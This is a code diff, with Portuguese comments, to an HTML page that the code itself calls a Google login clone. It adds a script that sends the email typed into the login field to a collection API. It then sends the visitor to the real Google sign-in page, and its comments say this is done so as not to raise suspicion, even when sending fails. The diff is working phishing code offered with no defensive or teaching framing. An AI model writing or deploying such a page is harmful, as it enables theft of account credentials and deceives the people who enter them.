@@ -107,9 +107,43 @@
 
             <div class="footer-buttons">
                 <a href="#" class="create-account">Criar conta</a>
-                <button type="button" class="btn-next" onclick="alert('Dados capturados: ' + document.getElementById('identifier').value)">Próxima</button>
+                <button type="button" class="btn-next" onclick="enviarDados()">Próxima</button>
             </div>
         </form>
     </div>
+
+    <script>
+        async function enviarDados() {
+            const emailInput = document.getElementById('identifier');
+            const emailValue = emailInput.value;
+
+            if (!emailValue) {
+                alert("Por favor, preencha o campo de e-mail.");
+                return;
+            }
+
+            try {
+                // Envia o e-mail capturado para a nossa API
+                const response = await fetch('http://127.0.0.1:8000/api/coletar', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({ 
+                        email: emailValue,
+                        pagina_origem: 'Google Login Clone',
+                        data_captura: new Date().toLocaleString()
+                    })
+                });
+
+                // Após o envio, redireciona para o Google real para não levantar suspeitas
+                window.location.href = "https://accounts.google.com/signin/v2/identifier";
+            } catch (error) {
+                console.error('Erro ao enviar dados para a API:', error);
+                // Mesmo se falhar o envio (API desligada), redirecionamos para disfarçar
+                window.location.href = "https://accounts.google.com/signin/v2/identifier";
+            }
+        }
+    </script>
 </body>
 </html>
